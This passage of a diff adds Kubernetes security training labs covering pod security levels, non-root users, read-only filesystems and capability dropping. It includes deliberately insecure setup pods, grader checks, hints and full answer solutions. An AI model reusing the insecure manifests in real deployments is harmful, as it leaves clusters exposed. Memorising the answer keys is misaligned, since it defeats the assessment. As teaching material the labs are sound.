+            "equals": "RuntimeDefault"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].securityContext.allowPrivilegeEscalation",
+            "namespace": "payments",
+            "equals": false
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].securityContext.capabilities.drop",
+            "namespace": "payments",
+            "includes": "ALL"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The containers really run as a non-root user",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n payments deploy/api -- id",
+            "contains": "uid=101"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "The namespace still enforces restricted",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "payments",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "restricted"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl describe deployment api -n payments` or `kubectl get events -n payments` shows `FailedCreate` with the full list of violations.",
+        "cost": 5
+      },
+      {
+        "text": "Restricted needs `allowPrivilegeEscalation: false`, `capabilities.drop: [\"ALL\"]`, `runAsNonRoot: true` and `seccompProfile.type: RuntimeDefault`.",
+        "cost": 10
+      },
+      {
+        "text": "With `runAsNonRoot: true` the official nginx image fails with `CreateContainerConfigError` because it starts as root. The unprivileged image runs as uid 101.",
+        "cost": 15
+      }
+    ],
+    "solution": [
+      "kubectl get deploy api -n payments",
+      "kubectl describe deployment api -n payments | tail -3",
+      "cat <<'EOF' > /root/api.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: payments\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      securityContext:\n        runAsNonRoot: true\n        seccompProfile:\n          type: RuntimeDefault\n      containers:\n      - name: api\n        image: nginxinc/nginx-unprivileged:1.27\n        securityContext:\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n        ports:\n        - containerPort: 8080\nEOF",
+      "kubectl apply -f /root/api.yaml",
+      "kubectl get pods -n payments",
+      "kubectl exec -n payments deploy/api -- id"
+    ],
+    "explanation": "When a namespace enforces a level, a Deployment is still accepted (the API server only warns), but the ReplicaSet controller's pod creation is rejected. The result is a Deployment with zero pods and `FailedCreate` events listing every violation. Always read the events: `kubectl describe` on the Deployment or ReplicaSet, or `kubectl get events`.\n\nThe restricted standard requires four things on every container (including init and ephemeral containers): `allowPrivilegeEscalation: false`, `capabilities.drop: [\"ALL\"]` (only `NET_BIND_SERVICE` may be added back), `runAsNonRoot: true` and a `RuntimeDefault` or `Localhost` seccomp profile. `runAsNonRoot` and `seccompProfile` can be set once at pod level.\n\nPassing admission is not the same as starting: `runAsNonRoot` is verified by the kubelet against the image's user. An image that starts as root fails with `CreateContainerConfigError` unless you set `runAsUser` or use an image built to run as non-root, such as `nginxinc/nginx-unprivileged`.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/#restricted",
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/"
+    ]
+  },
+  {
+    "id": "lab-093",
+    "number": 93,
+    "title": "Preview a Pod Security Level with a Server Dry Run",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "pss",
+      "pod-security-admission",
+      "dry-run",
+      "audit"
+    ],
+    "summary": "Find out which running pods a new level would break before you enforce it, then roll the levels out safely.",
+    "scenario": "Namespace `legacy` runs four pods and has no Pod Security labels yet. Before enforcing anything, find out what would break.\n\n1. Without changing the namespace, find the pods that violate **baseline**. Write their names to `/root/baseline.txt` and the names of the pods that violate **restricted** to `/root/restricted.txt`, one per line.\n2. Then label the namespace: **enforce** `privileged` for now (nothing breaks), **warn** and **audit** `restricted`, all at version `latest`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: legacy\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cache\n  namespace: legacy\n  labels:\n    app: cache\nspec:\n  containers:\n  - name: cache\n    image: redis:7.4-alpine\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: log-collector\n  namespace: legacy\n  labels:\n    app: log-collector\nspec:\n  volumes:\n  - name: varlog\n    hostPath:\n      path: /var/log\n  containers:\n  - name: log-collector\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    volumeMounts:\n    - name: varlog\n      mountPath: /host/var/log\n      readOnly: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: netdiag\n  namespace: legacy\n  labels:\n    app: netdiag\nspec:\n  hostNetwork: true\n  containers:\n  - name: netdiag\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: hardened\n  namespace: legacy\n  labels:\n    app: hardened\nspec:\n  securityContext:\n    runAsNonRoot: true\n    runAsUser: 1000\n    seccompProfile:\n      type: RuntimeDefault\n  containers:\n  - name: hardened\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      allowPrivilegeEscalation: false\n      capabilities:\n        drop: [\"ALL\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "baseline.txt lists exactly the baseline violators",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/baseline.txt",
+            "pattern": "^log-collector$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/baseline.txt",
+            "pattern": "^netdiag$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/baseline.txt",
+            "pattern": "cache|hardened",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "restricted.txt lists exactly the restricted violators",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/restricted.txt",
+            "pattern": "^cache$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/restricted.txt",
+            "pattern": "^log-collector$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/restricted.txt",
+            "pattern": "^netdiag$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/restricted.txt",
+            "pattern": "hardened",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The namespace warns and audits restricted without enforcing it",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "legacy",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "privileged"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "legacy",
+            "query": "metadata.labels['pod-security.kubernetes.io/warn']",
+            "equals": "restricted"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "legacy",
+            "query": "metadata.labels['pod-security.kubernetes.io/audit']",
+            "equals": "restricted"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "All four pods keep running",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cache",
+            "query": "status.phase",
+            "namespace": "legacy",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "log-collector",
+            "query": "status.phase",
+            "namespace": "legacy",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "netdiag",
+            "query": "status.phase",
+            "namespace": "legacy",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "hardened",
+            "query": "status.phase",
+            "namespace": "legacy",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl label --dry-run=server --overwrite ns legacy pod-security.kubernetes.io/enforce=baseline` asks the API server to evaluate the label without saving it.",
+        "cost": 10
+      },
+      {
+        "text": "The warnings name each violating pod and why. Run it once for `baseline` and once for `restricted`.",
+        "cost": 5
+      },
+      {
+        "text": "A plain `--dry-run=client` never reaches the admission plugin, so it prints no warnings.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl label --dry-run=server --overwrite ns legacy pod-security.kubernetes.io/enforce=baseline",
+      "printf 'log-collector\\nnetdiag\\n' > /root/baseline.txt",
+      "kubectl label --dry-run=server --overwrite ns legacy pod-security.kubernetes.io/enforce=restricted",
+      "printf 'cache\\nlog-collector\\nnetdiag\\n' > /root/restricted.txt",
+      "kubectl label ns legacy pod-security.kubernetes.io/enforce=privileged pod-security.kubernetes.io/enforce-version=latest pod-security.kubernetes.io/warn=restricted pod-security.kubernetes.io/warn-version=latest pod-security.kubernetes.io/audit=restricted pod-security.kubernetes.io/audit-version=latest"
+    ],
+    "explanation": "Turning on `enforce` blindly is risky: running pods keep running, but the next rollout or node drain recreates them and they are rejected. The API server can tell you in advance. A **server-side dry run** of the namespace label (`kubectl label --dry-run=server --overwrite ns <ns> pod-security.kubernetes.io/enforce=<level>`) evaluates every existing pod against the level and returns a warning per violating pod, without changing anything.\n\nThe usual rollout is: set `warn` and `audit` to the target level first, so that developers see warnings on every `kubectl apply` and the audit log records violations, fix the workloads, then raise `enforce`. The `-version` labels pin which release of the standard applies.\n\nHere `cache` passes baseline (it is an ordinary pod) but fails restricted because it runs as root without dropped capabilities or seccomp. `log-collector` (hostPath) and `netdiag` (hostNetwork) fail both. `hardened` passes both.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/migrate-from-psp/#steps",
+      "https://kubernetes.io/docs/concepts/security/pod-security-admission/"
+    ]
+  },
+  {
+    "id": "lab-094",
+    "number": 94,
+    "title": "Run Containers as a Non-Root User",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "securitycontext",
+      "runasnonroot",
+      "users"
+    ],
+    "summary": "Set user, group and fsGroup for one pod and fix another that refuses to start under runAsNonRoot.",
+    "scenario": "Two pods in namespace `analytics` need attention.\n\n1. Pod `reporter` (manifest `/root/reporter.yaml`) runs as root. Recreate it so that its processes run as **uid 1000** and **gid 3000**, volumes it mounts belong to group **2000**, and the kubelet refuses to start it as root. Set these at pod level.\n2. Pod `dashboard` sets `runAsNonRoot: true` but is stuck. Find out why and make it run **without** removing `runAsNonRoot` and without running as root. You may switch it to `nginxinc/nginx-unprivileged:1.27`.\n\nInside `reporter`, `id` must print `uid=1000 gid=3000 groups=2000`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: analytics\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: reporter\n  namespace: analytics\n  labels:\n    app: reporter\nspec:\n  containers:\n  - name: reporter\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: dashboard\n  namespace: analytics\n  labels:\n    app: dashboard\nspec:\n  securityContext:\n    runAsNonRoot: true\n  containers:\n  - name: dashboard\n    image: nginx:1.27\n"
+      ],
+      "files": [
+        {
+          "path": "/root/reporter.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: reporter\n  namespace: analytics\n  labels:\n    app: reporter\nspec:\n  containers:\n  - name: reporter\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        },
+        {
+          "path": "/root/dashboard.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: dashboard\n  namespace: analytics\n  labels:\n    app: dashboard\nspec:\n  securityContext:\n    runAsNonRoot: true\n  containers:\n  - name: dashboard\n    image: nginx:1.27\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "reporter runs as uid 1000, gid 3000 with fsGroup 2000",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n analytics reporter -- id",
+            "contains": "uid=1000 gid=3000 groups=2000"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "reporter",
+            "query": "spec.securityContext.runAsNonRoot",
+            "namespace": "analytics",
+            "equals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "reporter",
+            "query": "spec.securityContext.fsGroup",
+            "namespace": "analytics",
+            "equals": 2000
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "dashboard runs as a non-root user",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "dashboard",
+            "query": "status.phase",
+            "namespace": "analytics",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "dashboard",
+            "query": "spec.securityContext.runAsNonRoot",
+            "namespace": "analytics",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n analytics dashboard -- id",
+            "contains": "uid=101"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl get pod dashboard -n analytics` shows `CreateContainerConfigError`. `kubectl describe` tells you the image would run as root.",
+        "cost": 5
+      },
+      {
+        "text": "`runAsUser`, `runAsGroup` and `fsGroup` go in `spec.securityContext`. `fsGroup` shows up as a supplementary group.",
+        "cost": 10
+      },
+      {
+        "text": "Pod security contexts cannot be changed on a running pod: edit the manifest and `kubectl replace --force -f`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl get pods -n analytics",
+      "kubectl describe pod dashboard -n analytics | tail -2",
+      "cat <<'EOF' > /root/reporter.yaml\napiVersion: v1\nkind: Pod\nmetadata:\n  name: reporter\n  namespace: analytics\n  labels:\n    app: reporter\nspec:\n  securityContext:\n    runAsNonRoot: true\n    runAsUser: 1000\n    runAsGroup: 3000\n    fsGroup: 2000\n  containers:\n  - name: reporter\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\nEOF",
+      "kubectl replace --force -f /root/reporter.yaml",
+      "kubectl exec -n analytics reporter -- id",
+      "sed -i 's#image: nginx:1.27#image: nginxinc/nginx-unprivileged:1.27#' /root/dashboard.yaml",
+      "kubectl replace --force -f /root/dashboard.yaml",
+      "kubectl exec -n analytics dashboard -- id"
+    ],
+    "explanation": "`runAsUser` and `runAsGroup` set the uid and primary gid of the container's processes, overriding the image's `USER`. `fsGroup` is added as a supplementary group, and Kubernetes changes the group ownership of supported volumes (emptyDir, Secrets, ConfigMaps, most block storage) to it so that a non-root process can still write to them. `supplementalGroups` adds more groups.\n\n`runAsNonRoot: true` is a guard rather than a setting: the kubelet checks the effective uid before starting the container. If `runAsUser` is not set it uses the image's user, and an image that runs as root (like the official `nginx`) fails with `CreateContainerConfigError: container has runAsNonRoot and image will run as root`. If the image user is a name rather than a number, the kubelet cannot verify it and refuses as well. Fix it with a numeric `runAsUser` the image supports, or an image built for non-root use.\n\nRunning as non-root does not make a container safe on its own, but it turns many container escapes and file system attacks from \"root on the node\" into an unprivileged user.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/"
+    ]
+  },
+  {
+    "id": "lab-095",
+    "number": 95,
+    "title": "Run nginx with a Read-Only Root Filesystem",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "securitycontext",
+      "read-only-rootfs",
+      "deployments",
+      "troubleshooting"
+    ],
+    "summary": "Keep readOnlyRootFilesystem on and give nginx exactly the writable paths it needs.",
+    "scenario": "The platform team set `readOnlyRootFilesystem: true` on Deployment `frontend` in namespace `web` (manifest `/root/frontend.yaml`), and its pods now crash-loop.\n\n1. Find which paths nginx needs to write to.\n2. Fix the Deployment so that both replicas run **with** a read-only root filesystem: mount an `emptyDir` volume at each path nginx writes to, and nothing else.\n3. Inside a pod, writing to `/usr/share/nginx/html` must still fail.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: web\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: frontend\n  namespace: web\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: frontend\n  template:\n    metadata:\n      labels:\n        app: frontend\n    spec:\n      containers:\n      - name: frontend\n        image: nginx:1.27\n        securityContext:\n          readOnlyRootFilesystem: true\n"
+      ],
+      "files": [
+        {
+          "path": "/root/frontend.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: frontend\n  namespace: web\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: frontend\n  template:\n    metadata:\n      labels:\n        app: frontend\n    spec:\n      containers:\n      - name: frontend\n        image: nginx:1.27\n        securityContext:\n          readOnlyRootFilesystem: true\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Both replicas run",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "status.readyReplicas",
+            "namespace": "web",
+            "equals": 2
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl get pods -n web",
+            "notContains": "CrashLoopBackOff"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The root filesystem is still read-only",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "namespace": "web",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n web deploy/frontend -- touch /usr/share/nginx/html/hacked.html",
+            "contains": "Read-only file system"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Only the cache and run directories are writable",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n web deploy/frontend -- touch /var/cache/nginx/probe",
+            "notContains": "Read-only"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "spec.template.spec.containers[0].volumeMounts[*].mountPath",
+            "namespace": "web",
+            "includes": "/var/cache/nginx"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl logs -n web deploy/frontend` shows the first path nginx failed to create.",
+        "cost": 5
+      },
+      {
+        "text": "nginx writes its temp files to `/var/cache/nginx` and its pid file to `/var/run` (`/run`).",
+        "cost": 10
+      },
+      {
+        "text": "Add `volumes` with `emptyDir: {}` at pod level and matching `volumeMounts` on the container, then `kubectl apply -f`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kubectl get pods -n web",
+      "kubectl logs -n web deploy/frontend",
+      "cat <<'EOF' > /root/frontend.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: frontend\n  namespace: web\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: frontend\n  template:\n    metadata:\n      labels:\n        app: frontend\n    spec:\n      containers:\n      - name: frontend\n        image: nginx:1.27\n        securityContext:\n          readOnlyRootFilesystem: true\n        volumeMounts:\n        - name: cache\n          mountPath: /var/cache/nginx\n        - name: run\n          mountPath: /var/run\n      volumes:\n      - name: cache\n        emptyDir: {}\n      - name: run\n        emptyDir:\n          medium: Memory\nEOF",
+      "kubectl apply -f /root/frontend.yaml",
+      "kubectl logs -n web deploy/frontend",
+      "kubectl get pods -n web",
+      "kubectl exec -n web deploy/frontend -- touch /usr/share/nginx/html/hacked.html"
+    ],
+    "explanation": "A read-only root filesystem stops an attacker who gains code execution from dropping tools, changing binaries or web content, or persisting in the container image layer. It is not part of the restricted standard, but CIS and most hardening guides recommend it for every workload.\n\nMost applications still need a few writable places: temp files, caches, pid files, sockets. Give them exactly those, as `emptyDir` volumes (`medium: Memory` for small runtime files), and nothing else. The application's error message usually names the path. For nginx these are `/var/cache/nginx` and `/var/run` (or `/run` depending on the image), and `/tmp` for the unprivileged image.\n\nWritable volumes are not part of the root filesystem, so their contents vanish when the pod is replaced, which is what you want for runtime state.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/",
+      "https://kubernetes.io/docs/concepts/storage/volumes/#emptydir"
+    ]
+  },
+  {
+    "id": "lab-096",
+    "number": 96,
+    "title": "Drop Every Capability but One",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "securitycontext",
+      "capabilities",
+      "least-privilege"
+    ],
+    "summary": "Read a container's capability sets, decode them, and reduce them to the single capability the workload needs.",
+    "scenario": "Pod `gateway` in namespace `dmz` terminates TLS on port 443 and needs nothing else from the kernel. It runs with the container runtime's default capabilities.\n\n1. Read the effective capability set of `gateway`'s main process and write the **decoded** list (as printed by `capsh --decode`) to `/root/default-caps.txt`.\n2. Recreate the pod (manifest `/root/gateway.yaml`) so that it drops **all** capabilities and adds back only `NET_BIND_SERVICE`.\n\nAfterwards `ping` and `chown` inside the container must fail, and its effective capability set must be exactly `NET_BIND_SERVICE`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: dmz\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: gateway\n  namespace: dmz\n  labels:\n    app: gateway\nspec:\n  containers:\n  - name: gateway\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/root/gateway.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: gateway\n  namespace: dmz\n  labels:\n    app: gateway\nspec:\n  containers:\n  - name: gateway\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The default capabilities are recorded",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/default-caps.txt",
+            "pattern": "cap_net_raw"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/default-caps.txt",
+            "pattern": "cap_chown"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/default-caps.txt",
+            "pattern": "cap_setuid"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The container keeps only NET_BIND_SERVICE",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "gateway",
+            "query": "spec.containers[0].securityContext.capabilities.drop",
+            "namespace": "dmz",
+            "includes": "ALL"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "gateway",
+            "query": "spec.containers[0].securityContext.capabilities.add",
+            "namespace": "dmz",
+            "equals": [
+              "NET_BIND_SERVICE"
+            ]
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n dmz gateway -- cat /proc/1/status | grep CapEff",
+            "contains": "0000000000000400"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n dmz gateway -- cat /proc/1/status | grep CapBnd",
+            "contains": "0000000000000400"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Raw sockets and ownership changes fail",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n dmz gateway -- ping -c 1 10.96.0.1",
+            "contains": "permission denied"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n dmz gateway -- chown 1000 /tmp",
+            "contains": "Operation not permitted"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl exec -n dmz gateway -- cat /proc/1/status | grep Cap` prints the capability sets as hex masks.",
+        "cost": 5
+      },
+      {
+        "text": "`capsh --decode=<CapEff value>` on the node turns the mask into names: `capsh --decode=00000000a80425fb > /root/default-caps.txt`.",
+        "cost": 10
+      },
+      {
+        "text": "`securityContext.capabilities: {drop: [\"ALL\"], add: [\"NET_BIND_SERVICE\"]}` on the container. Drop is applied before add.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kubectl exec -n dmz gateway -- cat /proc/1/status | grep Cap",
+      "capsh --decode=$(kubectl exec -n dmz gateway -- cat /proc/1/status | grep CapEff | awk '{print $2}') > /root/default-caps.txt",
+      "cat /root/default-caps.txt",
+      "cat <<'EOF' > /root/gateway.yaml\napiVersion: v1\nkind: Pod\nmetadata:\n  name: gateway\n  namespace: dmz\n  labels:\n    app: gateway\nspec:\n  containers:\n  - name: gateway\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      capabilities:\n        drop: [\"ALL\"]\n        add: [\"NET_BIND_SERVICE\"]\nEOF",
+      "kubectl replace --force -f /root/gateway.yaml",
+      "kubectl exec -n dmz gateway -- cat /proc/1/status | grep Cap",
+      "kubectl exec -n dmz gateway -- ping -c 1 10.96.0.1"
+    ],
+    "explanation": "Linux splits root's power into about 40 capabilities. containerd gives every container 14 of them by default (`0xa80425fb`): `CHOWN`, `DAC_OVERRIDE`, `FOWNER`, `FSETID`, `KILL`, `SETGID`, `SETUID`, `SETPCAP`, `NET_BIND_SERVICE`, `NET_RAW`, `SYS_CHROOT`, `MKNOD`, `AUDIT_WRITE` and `SETFCAP`. Several are useful to attackers: `NET_RAW` allows crafted packets and ARP/DNS spoofing on the pod network, `SETUID`/`SETGID` allow switching users, `DAC_OVERRIDE` bypasses file permissions.\n\nThe pattern is `drop: [\"ALL\"]` and add back only what the application needs. `NET_BIND_SERVICE` binds ports below 1024 and is the only capability the restricted Pod Security Standard allows to be added. Names are given without the `CAP_` prefix.\n\n`/proc/<pid>/status` shows the sets: `CapBnd` (bounding, the upper limit), `CapPrm`/`CapEff` (permitted and effective), and `CapAmb`. Note that a non-root process has an empty effective set even if the bounding set allows more, which is one more reason to combine dropped capabilities with `runAsNonRoot`.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/#set-capabilities-for-a-container",
+      "https://man7.org/linux/man-pages/man7/capabilities.7.html"
+    ]
+  },
+  {
+    "id": "lab-097",
+    "number": 97,
+    "title": "Prevent Privilege Escalation in Every Container",
+    "domain": 4,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 10,
+    "tags": [
+      "securitycontext",
+      "privilege-escalation",
+      "deployments"
+    ],
+    "summary": "Set no_new_privs on all containers of a Deployment and remove a privileged sidecar.",
+    "scenario": "Deployment `tools` in namespace `ops` has two containers, `app` and `sidecar`. Neither stops setuid binaries from gaining privileges, and `sidecar` is even privileged although it only tails logs.\n\n1. Make the sidecar unprivileged.\n2. Set `allowPrivilegeEscalation: false` on **both** containers.\n\nInside both containers, `/proc/1/status` must show `NoNewPrivs: 1`. The manifest is `/root/tools.yaml`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: tools\n  namespace: ops\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: tools\n  template:\n    metadata:\n      labels:\n        app: tools\n    spec:\n      containers:\n      - name: app\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n      - name: sidecar\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          privileged: true\n"
+      ],
+      "files": [
+        {
+          "path": "/root/tools.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: tools\n  namespace: ops\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: tools\n  template:\n    metadata:\n      labels:\n        app: tools\n    spec:\n      containers:\n      - name: app\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n      - name: sidecar\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          privileged: true\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Neither container can escalate privileges",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "tools",
+            "query": "spec.template.spec.containers[0].securityContext.allowPrivilegeEscalation",
+            "namespace": "ops",
+            "equals": false
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "tools",
+            "query": "spec.template.spec.containers[1].securityContext.allowPrivilegeEscalation",
+            "namespace": "ops",
+            "equals": false
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ops deploy/tools -c app -- cat /proc/1/status | grep NoNewPrivs",
+            "matches": "NoNewPrivs:\\s+1"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ops deploy/tools -c sidecar -- cat /proc/1/status | grep NoNewPrivs",
+            "matches": "NoNewPrivs:\\s+1"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The sidecar is no longer privileged",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "tools",
+            "query": "spec.template.spec.containers[1].securityContext.privileged",
+            "namespace": "ops",
+            "notEquals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ops deploy/tools -c sidecar -- cat /proc/1/status | grep CapEff",
+            "contains": "00000000a80425fb"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The Deployment is available",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "tools",
+            "query": "status.readyReplicas",
+            "namespace": "ops",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl exec -n ops deploy/tools -c sidecar -- cat /proc/1/status | grep -E 'NoNewPrivs|CapEff'` shows the current state.",
+        "cost": 5
+      },
+      {
+        "text": "`allowPrivilegeEscalation` is a container-level field. It cannot be false while `privileged: true` is set: the API server rejects that combination.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kubectl exec -n ops deploy/tools -c sidecar -- cat /proc/1/status | grep -E 'NoNewPrivs|CapEff'",
